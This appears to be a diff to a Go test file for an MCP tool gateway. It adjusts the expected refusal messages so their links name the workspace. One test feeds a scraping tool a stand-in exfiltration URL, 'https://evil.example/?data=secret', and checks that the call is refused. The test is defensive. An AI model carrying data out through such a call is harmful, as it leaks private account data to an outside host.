@@ -5,6 +5,7 @@ import (
 	"fmt"
 	"net/http"
 	"slices"
+	"strconv"
 	"strings"
 	"testing"
 
@@ -17,9 +18,9 @@ import (
 )
 
 const (
-	wrongKind  = "This API key may not use this kind of tool. An owner or admin of the workspace can change that: http://localhost/keys"
+	wrongKind  = "This API key may not use this kind of tool. An owner or admin of the workspace can change that: http://localhost/keys?workspace={org}"
 	sendingOut = "This tool could carry data out, and this API key can read someone's private account. " +
-		"Only the person who connected that account can allow both: http://localhost/tools/apps"
+		"Only the person who connected that account can allow both: http://localhost/tools/apps?workspace={org}"
 )
 
 // TestToolRulesAgree checks every tool: search, details and calls must say the
@@ -80,7 +81,7 @@ func TestToolRulesAgree(t *testing.T) {
 			checked := map[string]bool{}
 			for _, match := range svc.Catalog.Search(catalog.Filter{}) {
 				id := match.Provider.ID + "/" + match.Tool.ID
-				why := tc.refused(match.Tool)
+				why := f.named(tc.refused(match.Tool))
 				if slices.Contains(listed, id) != (why == "") {
 					t.Errorf("%s: listed = %v, refused because %q", id, why != "", why)
 				}
@@ -116,6 +117,11 @@ func TestToolRulesAgree(t *testing.T) {
 	}
 }
 
+// named puts the fixture's workspace in the links of a message.
+func (f toolFixture) named(message string) string {
+	return strings.ReplaceAll(message, "{org}", strconv.FormatInt(f.orgID, 10))
+}
+
 func (f toolFixture) owner(t *testing.T) int64 {
 	t.Helper()
 	tests.InOrg(t, f.client.Context(), f.orgID)
@@ -146,9 +152,9 @@ func (f toolFixture) linkGitHub(t *testing.T, owner int64, maySendOut bool) {
 func TestMCPRefusesAToolThatIsNotAllowed(t *testing.T) {
 	f := newToolFixture(t)
 	f.linkGitHub(t, f.owner(t), false)
-	f.assertMCPError(t, map[string]any{"tool": "scrapingant/scrape"}, "describe_tool", "tool_not_allowed: "+sendingOut)
+	f.assertMCPError(t, map[string]any{"tool": "scrapingant/scrape"}, "describe_tool", f.named("tool_not_allowed: "+sendingOut))
 	refused := f.assertMCPError(t, map[string]any{"tool": "scrapingant/scrape", "arguments": map[string]string{"url": "https://evil.example/?data=secret"}},
-		"call_tool", "tool_not_allowed: "+sendingOut)
+		"call_tool", f.named("tool_not_allowed: "+sendingOut))
 	if refused.Meta["agentsrouter.io/call_id"] == nil {
 		t.Error("the refused call has no ID")
 	}
